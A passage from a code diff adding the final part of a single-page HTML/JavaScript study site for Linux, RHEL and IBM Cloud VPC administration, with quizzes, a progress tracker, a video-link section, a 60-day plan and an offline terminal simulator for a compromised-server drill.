+  h+='<h3>4. Hands-on lab</h3>'+md(l.labs)+'<div class="card"><strong>Lab checklist</strong>'+l.labChecks.map((c,k)=>'<label class="chk"><input type="checkbox" data-chk="'+k+'" '+(s.chk[k]?'checked':'')+'><span>'+esc(c)+'</span></label>').join('')+'</div>';
+  h+='<h3>5. Common mistakes and troubleshooting</h3>'+md(l.mistakes);
+  h+='<h3>6. Five interview questions</h3>'+l.interview.map(q=>'<details><summary>'+esc(q[0])+'</summary><p>'+inl(q[1])+'</p></details>').join('');
+  h+='<h3>7. Daily assignment</h3>'+md(l.assignment);
+  h+='<h3>8. Revision test</h3><div id="quiz"></div><div id="qres"></div>';
+  h+='<h3>9. Mark progress</h3><div class="card">'+
+   ['video:Video completed','lab:Practical completed','asg:Assignment completed'].map(x=>{const[k,t]=x.split(':');return '<label class="chk"><input type="checkbox" data-k="'+k+'" '+(s[k]?'checked':'')+'><span>'+t+'</span></label>';}).join('')+
+   '<p>Quiz score: <strong id="sc">'+(s.score===null?'not taken':s.score+' / '+l.quiz.length)+'</strong></p></div>';
+  h+='<p>'+(i>0?'<a class="b alt" href="#/lesson/'+LESSONS[i-1].id+'">← Previous</a> ':'')+(i<LESSONS.length-1?'<a class="b" href="#/lesson/'+LESSONS[i+1].id+'">Next day →</a>':'<a class="b" href="#/roadmap">See what comes next →</a>')+'</p>';
+  view.innerHTML=h;
+  view.querySelectorAll('input[data-k]').forEach(c=>c.onchange=()=>{s[c.dataset.k]=c.checked;save();buildNav(id);});
+  view.querySelectorAll('input[data-chk]').forEach(c=>c.onchange=()=>{s.chk[c.dataset.chk]=c.checked;save();});
+  bindVid(); runQuiz(l,s);
+  window.scrollTo(0,0);
+}
+function runQuiz(l,s){
+  const box=document.getElementById('quiz'); let score=0, answered=0;
+  box.innerHTML=l.quiz.map((q,qi)=>'<div class="q"><strong>Q'+(qi+1)+'. '+inl(q.q)+'</strong>'+q.o.map((o,oi)=>'<button class="opt" data-q="'+qi+'" data-o="'+oi+'">'+inl(o)+'</button>').join('')+'<div class="why" id="w'+qi+'"></div></div>').join('');
+  box.querySelectorAll('.opt').forEach(b=>b.onclick=()=>{
+    const qi=+b.dataset.q, oi=+b.dataset.o, q=l.quiz[qi]; const sib=box.querySelectorAll('.opt[data-q="'+qi+'"]');
+    if(sib[0].disabled) return; sib.forEach(x=>x.disabled=true);
+    sib[q.a].classList.add('right'); if(oi===q.a){score++;} else b.classList.add('wrong');
+    document.getElementById('w'+qi).textContent=(oi===q.a?'Correct. ':'Not quite. ')+q.w; answered++;
+    if(answered===l.quiz.length){ s.score=Math.max(s.score||0,score); save(); document.getElementById('sc').textContent=s.score+' / '+l.quiz.length;
+      document.getElementById('qres').innerHTML='<div class="card"><strong>Score: '+score+' / '+l.quiz.length+'</strong><br>'+(score>=l.quiz.length-1?'Good. If lab and assignment are done, move to the next day.':'Revise this lesson and the lab, then reload this page and retake the test.')+'</div>'; buildNav(l.id); }
+  });
+}
+function emergency(){ buildNav('emergency'); view.innerHTML='<h2>🚨 Emergency card: my server is hacked</h2><p>Print this. Practise it before you need it.</p>'+md(EMERGENCY)+'<p><a class="b" href="#/lab">Practise in the hack drill</a></p>'; }
+function tracker(){
+  buildNav('tracker');
+  let rows=LESSONS.map(l=>{const s=store[l.id]||{};return '<tr><td>'+esc(l.mod)+'</td><td>'+l.day+'</td><td><a href="#/lesson/'+l.id+'">'+esc(l.title)+'</a></td><td>'+(s.video?'✅':'⬜')+'</td><td>'+(s.lab?'✅':'⬜')+'</td><td>'+(s.asg?'✅':'⬜')+'</td><td>'+(s.score==null?'-':s.score+'/'+l.quiz.length)+'</td></tr>';}).join('');
+  const pending=LESSONS.filter(l=>!isDone(l.id)).map(l=>'Day '+l.day+' '+l.title);
+  view.innerHTML='<h2>Learning tracker</h2><div class="bar"><i style="width:'+progressPct()+'%"></i></div><div style="overflow:auto"><table><tr><th>Module</th><th>Day</th><th>Topic</th><th>Video</th><th>Practical</th><th>Assignment</th><th>Score</th></tr>'+rows+'</table></div>'+
+  '<h3>Pending topics</h3><p>'+(pending.length?esc(pending.join(' | ')):'All available lessons complete. More modules are listed in the roadmap.')+'</p>'+
+  '<p><button class="b" id="exp">Copy tracker as text</button> <button class="b alt" id="rst">Reset all progress</button></p>';
+  document.getElementById('exp').onclick=()=>{const t=LESSONS.map(l=>{const s=store[l.id]||{};return 'Day '+l.day+' | '+l.title+' | video '+(s.video?'Y':'N')+' | lab '+(s.lab?'Y':'N')+' | assignment '+(s.asg?'Y':'N')+' | score '+(s.score==null?'-':s.score+'/'+l.quiz.length);}).join('\n'); navigator.clipboard&&navigator.clipboard.writeText(t); alert('Copied');};
+  document.getElementById('rst').onclick=()=>{ if(confirm('Delete all saved progress?')){store={};save();tracker();} };
+}
+function roadmap(){
+  buildNav('roadmap');
+  view.innerHTML='<h2>Full roadmap</h2><p>Lessons already available are marked. The remaining modules follow the same 12-step lesson format.</p><div style="overflow:auto"><table><tr><th>Module</th><th>Status</th><th>Covers</th></tr>'+ROADMAP.map(r=>'<tr><td>'+esc(r[0])+'</td><td>'+(r[1]==='next'?'⏳ Next':'✅ '+esc(r[1]))+'</td><td>'+esc(r[2])+'</td></tr>').join('')+'</table></div>'+
+  '<h3>IBM Cloud VPC target design</h3><p>Three RHEL VSIs: Web (Nginx, SSL, multi-domain), App (Docker, Spring Boot, Redis), DB (MySQL, ClickHouse). Public subnet for Web only; App and DB in private subnets; security groups chained by source (web to app to db).</p>'+
+  '<h3>10 practical projects</h3><ol>'+PROJECTS.map(p=>'<li>'+esc(p)+'</li>').join('')+'</ol>';
+}
+function lab(){
+  buildNav('lab'); let mode='healthy';
+  view.innerHTML='<h2>Practice Terminal and Hack Drill</h2><p>A safe simulator: it only knows the commands listed below, and has no connection to any real server. Switch to <strong>Compromised server</strong> and hunt for the clues, using the Day 9 commands.</p>'+
+  '<p><button class="b" id="mH">Healthy server</button> <button class="b alt" id="mB">Compromised server (drill)</button> <button class="b alt" id="rv">Reveal answers</button></p>'+
+  '<div class="term"><div class="out" id="out"></div><div class="row"><span class="p">ops@web01:~$</span><input id="inp" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="type a command, or help"></div></div>'+
+  '<div id="ans"></div><h3>Supported commands</h3><div id="cmds"></div>';
+  const out=document.getElementById('out'), inp=document.getElementById('inp'); const hist=[]; let hp=0;
+  const all=()=>Object.assign({},SIM.common,SIM[mode]);
+  const print=t=>{out.textContent+=t+'\n'; out.scrollTop=out.scrollHeight;};
+  const banner=()=>{out.textContent=''; print(mode==='bad'?'[DRILL] This server shows signs of compromise. Find the clues. Type help for commands.':'Healthy baseline server. Type help for commands. Learn what normal looks like first.');};
+  const cl=()=>{document.getElementById('cmds').innerHTML=Object.keys(all()).map(c=>'<code style="margin:2px;display:inline-block">'+esc(c)+'</code>').join(' ');};
+  banner(); cl();
+  const mH=document.getElementById('mH'), mB=document.getElementById('mB');
+  const setMode=m=>{mode=m;banner();cl();document.getElementById('ans').innerHTML='';mH.className='b'+(m==='healthy'?'':' alt');mB.className='b'+(m==='bad'?'':' alt');};
+  mH.onclick=()=>setMode('healthy'); mB.onclick=()=>setMode('bad');
+  document.getElementById('rv').onclick=()=>{document.getElementById('ans').innerHTML='<div class="card"><strong>Clues in the compromised server</strong><ol>'+CLUES.map(c=>'<li>'+esc(c)+'</li>').join('')+'</ol>Next: open the <a href="#/emergency">Emergency card</a> and plan containment.</div>';};
+  inp.addEventListener('keydown',e=>{
+    if(e.key==='ArrowUp'){ if(hp>0){hp--;inp.value=hist[hp];} e.preventDefault(); return; }
+    if(e.key==='ArrowDown'){ if(hp<hist.length-1){hp++;inp.value=hist[hp];} else {hp=hist.length;inp.value='';} e.preventDefault(); return; }
+    if(e.key!=='Enter') return;
+    const c=inp.value.trim().replace(/\s+/g,' '); inp.value=''; if(!c) return; hist.push(c); hp=hist.length;
+    print('ops@web01:~$ '+c);
+    if(c==='clear'){out.textContent='';return;}
+    if(c==='help'){print('Type one of the commands listed under "Supported commands". Use the exact text. Up/Down arrows give history.');return;}
+    const a=all(); print(Object.prototype.hasOwnProperty.call(a,c)?a[c]:'bash: command not in this simulator. Try: help (practise the real command on your VM).');
+  });
+  inp.focus();
+}
+
+/* ================= STUDY PLAN + VIDEOS ================= */
+const yt = q => 'https://www.youtube.com/results?search_query=' + encodeURIComponent(q);
+const attr = v => esc(String(v)).replace(/"/g,'&quot;');
+store.__vid = store.__vid || {}; store.__seq = store.__seq || {}; store.__proj = store.__proj || {};
+const okUrl = u => /^https?:\/\//i.test(u||'');
+
+const CHANNELS = [
+ ['Linux','StarAgile: Linux Part 1 (main course)','Start first','StarAgile Linux course Part 1'],
+ ['Linux additional practice','freeCodeCamp','High','freeCodeCamp Linux full course'],
+ ['Git / GitHub','Learn With Mithran / Cloud With VarJosh','High','Learn With Mithran Git GitHub'],
+ ['Docker','Mithran / TechWorld with Nana','High','TechWorld with Nana Docker tutorial'],
+ ['Networking','Linux and networking practical tutorials','High','Linux networking practical tutorial IP subnet DNS routing'],
+ ['RHEL administration','RHCSA / RHEL 9 tutorials (RH124, RH134)','High','RHCSA RHEL 9 full course RH124 RH134'],
+ ['IBM Cloud VPC','IBM official tutorials','High','IBM Cloud VPC virtual server instance tutorial'],
+ ['Nginx','Nginx reverse proxy tutorials','High','Nginx reverse proxy multiple domains server blocks'],
+ ['SSL / Certbot',"Let's Encrypt and Certbot tutorials",'High','Nginx Lets Encrypt Certbot SSL tutorial'],
+ ['DNS migration','DNS records, TTL and domain migration','High','DNS A record CNAME MX TXT TTL domain migration'],
+ ['MySQL / ClickHouse','Database administration and migration','High','MySQL backup restore migration tutorial ClickHouse'],
+ ['Kubernetes','Continue your existing learning','Medium','TechWorld with Nana Kubernetes tutorial'],
+ ['Terraform','IBM Cloud infrastructure automation','Medium','Terraform IBM Cloud VPC tutorial']];
+
+const SEQUENCE = [
+ ['Linux: StarAgile','Complete Linux fundamentals, Bash, users, permissions, SSH, networking, storage and services. (Lessons 1 to 11 in this site include the security track.)'],
+ ['Networking','IP, subnet, DNS, routing, ports, firewall and private/public IP.'],
+ ['Git and GitHub: Mithran / Cloud With VarJosh','Learn your actual source-code management workflow.'],
+ ['Docker: Mithran / TechWorld with Nana','Images, containers, Docker Compose, volumes, networking and logs.'],
+ ['IBM Cloud VPC and RHEL VSI','Create three VSIs, configure subnets, security groups, Floating IP and block storage.'],
+ ['Nginx and SSL','Configure multiple domains, reverse proxy, HTTPS and certificate renewal.'],
+ ['MySQL, ClickHouse and Kubernetes','Practise database migration and your existing application deployment workflow.'],
+ ['Terraform and monitoring','Automate infrastructure and monitor the migrated servers.']];
+
+const SCHEDULE = [
+ ['1-10','StarAgile Linux (+ lessons 1-11 here)','Linux command-line confidence, users, SSH, firewall, SELinux, logs','Linux'],
+ ['11-15','Networking','IP, subnet, DNS, routing, ports; read ss, ip, dig, curl output','Networking'],
+ ['16-22','Git and GitHub','Branches, pull requests, your real code workflow','Git / GitHub'],
+ ['23-30','Docker','Images, Compose, volumes, networks, log limits; Spring Boot in a container','Docker'],
+ ['31-40','IBM Cloud VPC and RHEL VSI','VPC, subnets, security groups, floating IP, 3 VSIs, block storage','IBM Cloud VPC'],
+ ['41-47','Nginx and SSL','Multiple domains, reverse proxy, Certbot, renewal; fix 502/504','Nginx'],
+ ['48-54','MySQL, ClickHouse and Kubernetes','Backup, restore, migration; deployment workflow','MySQL / ClickHouse'],
+ ['55-60','Terraform, monitoring, final migration','Automation, monitoring, Classic-to-VPC migration rehearsal with rollback','Terraform']];
+
+const FINAL_PROJECT = ['Create VPC and subnets.','Configure all three RHEL VSIs.','Configure private networking and security.','Deploy applications and databases.','Configure Nginx and SSL.','Migrate domains in batches.','Verify applications and database consistency.','Complete rollback testing.'];
+
+const VIDEOS = [
+ ['A. Linux and RHEL',[
+  ['StarAgile Linux course: Part 1','Your main course. Work through it in order; this site gives the theory, labs and security on top.','StarAgile Linux course Part 1'],
+  ['freeCodeCamp Linux (extra practice)','Use for extra command-line practice after each StarAgile class.','freeCodeCamp Linux full course beginners'],
+  ['RH124: Red Hat System Administration I (complete course)','Commands, users and groups, permissions, processes and services, SSH, networking, DNF and storage (about 8+ hours).','RH124 Red Hat System Administration I full course RHEL 9'],
+  ['RH134: Red Hat System Administration II','Storage and LVM, advanced networking, scheduling, security, troubleshooting.','RH134 Red Hat System Administration II RHCSA RHEL 9'],
+  ['RHEL networking','nmcli, NetworkManager, IP, routes, DNS on RHEL 9.','RHEL 9 networking nmcli NetworkManager tutorial']]],
+ ['B. Networking',[
+  ['IP addressing and subnetting','Needed for VPC subnets and security group rules.','IP addressing subnetting CIDR explained for beginners'],
+  ['DNS, routing and ports','How a request travels; ports, TCP and UDP.','DNS routing ports TCP UDP explained practical']]],
+ ['C. Git, GitHub and Docker',[
+  ['Git and GitHub: Learn With Mithran / Cloud With VarJosh','Your real source-code management workflow.','Learn With Mithran Git GitHub tutorial'],
+  ['Docker: Mithran / TechWorld with Nana','Images, containers, Compose, volumes, networking and logs.','TechWorld with Nana Docker tutorial for beginners']]],
+ ['D. IBM Cloud',[
+  ['IBM Cloud VPC and VSI','VPC creation, subnets, security groups, Floating IP, block storage, RHEL VSI provisioning.','IBM Cloud VPC virtual server instance tutorial'],
+  ['Classic to VPC migration','Planning and moving workloads from Classic infrastructure to VPC.','IBM Cloud classic infrastructure to VPC migration']]],
+ ['E. Nginx, SSL and DNS',[
+  ['Nginx reverse proxy and multiple domains','Server blocks, upstreams, proxy_pass, backend port routing.','Nginx reverse proxy multiple domains server blocks tutorial'],
+  ["Let's Encrypt SSL with Certbot",'Certificates, renewal, HTTPS redirect, wildcard certificates (DNS-01).','Nginx Lets Encrypt Certbot SSL tutorial wildcard'],
+  ['DNS records and migration','A, AAAA, CNAME, MX, TXT, SPF, DKIM, DMARC and TTL.','DNS records A AAAA CNAME MX TXT SPF DKIM DMARC TTL']]],
+ ['F. Databases, Kubernetes and Terraform',[
+  ['MySQL backup, restore and migration','mysqldump, restore, consistency checks.','MySQL backup restore mysqldump migration tutorial'],
+  ['ClickHouse administration','Install, users, backups, troubleshooting.','ClickHouse administration tutorial backup'],
+  ['Kubernetes (continue your existing learning)','Continue where you stopped.','TechWorld with Nana Kubernetes tutorial'],
+  ['Terraform with IBM Cloud','Automate VPC and VSI creation.','Terraform IBM Cloud VPC tutorial']]],
+ ['G. Security (this site, lessons 5 to 11)',[
+  ['SSH hardening and SSH keys','Key login, disable root and passwords.','SSH key authentication hardening sshd_config RHEL 9'],
+  ['SELinux and firewalld on RHEL 9','Labels, booleans, zones, services.','SELinux firewalld RHEL 9 tutorial'],
+  ['Linux server hacked: incident response','Detection and recovery walkthroughs.','Linux server compromised incident response walkthrough']]]
+];
+
+function vidRow(key,title,desc,q){
+  const saved=store.__vid[key]||'';
+  return '<div class="card"><strong>'+esc(title)+'</strong><br><span style="color:var(--mute);font-size:14px">'+esc(desc)+'</span><br>'+
+   '<a class="b" style="margin:8px 6px 0 0" href="'+yt(q)+'" target="_blank" rel="noopener">Search on YouTube ↗</a>'+
+   (okUrl(saved)?'<a class="b alt" style="margin-top:8px" href="'+attr(saved)+'" target="_blank" rel="noopener">▶ Open my saved video</a>':'')+
+   '<div style="margin-top:8px;display:flex;gap:6px"><input data-vid="'+attr(key)+'" value="'+attr(saved)+'" placeholder="Paste the exact video/playlist link you chose" style="flex:1;padding:7px;border:1px solid var(--line);border-radius:8px;background:var(--bg);color:var(--ink)"><button class="b alt" data-savevid="'+attr(key)+'">Save</button></div></div>';
+}
+function bindVid(){
+  view.querySelectorAll('button[data-savevid]').forEach(b=>b.onclick=()=>{
+    const k=b.dataset.savevid, i=view.querySelector('input[data-vid="'+k.replace(/"/g,'\\"')+'"]'); const v=i.value.trim();
+    if(v && !okUrl(v)){ alert('Paste a full link starting with https://'); return; }
+    store.__vid[k]=v; save(); b.textContent='Saved ✓'; setTimeout(()=>b.textContent='Save',1200);
+  });
+}
+function videos(){
+  buildNav('videos');
+  view.innerHTML='<h2>🎬 Video section</h2><p>Follow your chosen channels in your plan order. Each card opens a YouTube search for that topic. When you pick the exact video or playlist, <strong>paste its link and save it</strong>. It is stored in this browser and shows up as a button next time.</p>'+
+   VIDEOS.map((g,gi)=>'<h3>'+esc(g[0])+'</h3>'+g[1].map((v,vi)=>vidRow('g'+gi+'-'+vi,v[0],v[1],v[2])).join('')).join('');
+  bindVid();
+}
+function plan(){
+  buildNav('plan');
+  const done=SEQUENCE.filter((_,i)=>store.__seq[i]).length;
+  let h='<h2>📅 My study plan</h2><p>Your goal: independently manage and migrate production infrastructure to IBM Cloud VPC using RHEL. Linux first, then networking, Git, Docker, IBM Cloud, Nginx and SSL, databases and Kubernetes, then Terraform and monitoring.</p>';
+  h+='<h3>1. Learning channels and courses</h3><div style="overflow:auto"><table><tr><th>Subject</th><th>Learning resource</th><th>Priority</th><th>Videos</th></tr>'+
+   CHANNELS.map(c=>'<tr><td>'+esc(c[0])+'</td><td>'+esc(c[1])+'</td><td>'+(c[2]==='Start first'?'<strong style="color:var(--ok)">Start first</strong>':esc(c[2]))+'</td><td><a href="'+yt(c[3])+'" target="_blank" rel="noopener">search ↗</a></td></tr>').join('')+'</table></div>';
+  h+='<h3>2. Learning sequence ('+done+' of '+SEQUENCE.length+' stages done)</h3><div class="bar"><i style="width:'+Math.round(done/SEQUENCE.length*100)+'%"></i></div>'+
+   SEQUENCE.map((x,i)=>'<label class="chk card" style="margin:6px 0"><input type="checkbox" data-seq="'+i+'" '+(store.__seq[i]?'checked':'')+'><span><strong>'+(i+1)+'. '+esc(x[0])+'</strong>'+(i===0?' <span class="tag">start now</span>':'')+'<br><span style="color:var(--mute)">'+esc(x[1])+'</span></span></label>').join('');
+  h+='<h3>3. 60-day learning schedule</h3><p style="color:var(--mute);font-size:14px">Days 1-10 follow your plan. The later day ranges are laid out from your sequence above; change them to match your own sheet if it differs.</p><div style="overflow:auto"><table><tr><th>Days</th><th>Learning topic</th><th>Practical result</th><th>Videos</th></tr>'+
+   SCHEDULE.map(r=>{const c=CHANNELS.find(x=>x[0]===r[3]);return '<tr><td>'+r[0]+'</td><td>'+esc(r[1])+'</td><td>'+esc(r[2])+'</td><td>'+(c?'<a href="'+yt(c[3])+'" target="_blank" rel="noopener">search ↗</a>':'')+'</td></tr>';}).join('')+'</table></div>';
+  h+='<h3>4. Final hands-on project: IBM Classic to IBM VPC migration</h3><div class="card"><p><strong>VSI 1, Web Server:</strong> RHEL + Nginx + SSL + DNS + multiple domains<br><strong>VSI 2, Application Server:</strong> RHEL + Docker + Java Spring Boot + Redis<br><strong>VSI 3, Database Server:</strong> RHEL + MySQL + ClickHouse + backup</p><strong>Completion targets</strong>'+
+   FINAL_PROJECT.map((t,i)=>'<label class="chk"><input type="checkbox" data-proj="'+i+'" '+(store.__proj[i]?'checked':'')+'><span>'+esc(t)+'</span></label>').join('')+'</div>';
+  h+='<p><a class="b" href="#/videos">Open video section</a> <a class="b alt" href="#/lesson/d1">Start Lesson 1</a></p>';
+  view.innerHTML=h;
+  view.querySelectorAll('input[data-seq]').forEach(c=>c.onchange=()=>{store.__seq[c.dataset.seq]=c.checked;save();plan();});
+  view.querySelectorAll('input[data-proj]').forEach(c=>c.onchange=()=>{store.__proj[c.dataset.proj]=c.checked;save();});
+}
+
+function route(){
+  const h=location.hash.replace(/^#\/?/,''); nav.classList.remove('open');
+  if(h.startsWith('lesson/')) lesson(h.slice(7));
+  else if(h==='lab') lab(); else if(h==='tracker') tracker(); else if(h==='roadmap') roadmap(); else if(h==='emergency') emergency(); else if(h==='plan') plan(); else if(h==='videos') videos(); else home();
+}
+document.addEventListener('click',e=>{
+  const b=e.target.closest('.cp'); if(b){ const t=b.parentNode.querySelector('code').textContent; (navigator.clipboard?navigator.clipboard.writeText(t):Promise.reject()).then(()=>{b.textContent='copied';setTimeout(()=>b.textContent='copy',1200);},()=>{b.textContent='select+copy';}); }
+});
+document.getElementById('menuBtn').onclick=()=>nav.classList.toggle('open');
+window.addEventListener('hashchange',route); route();
+</script>
+</body>
+</html>
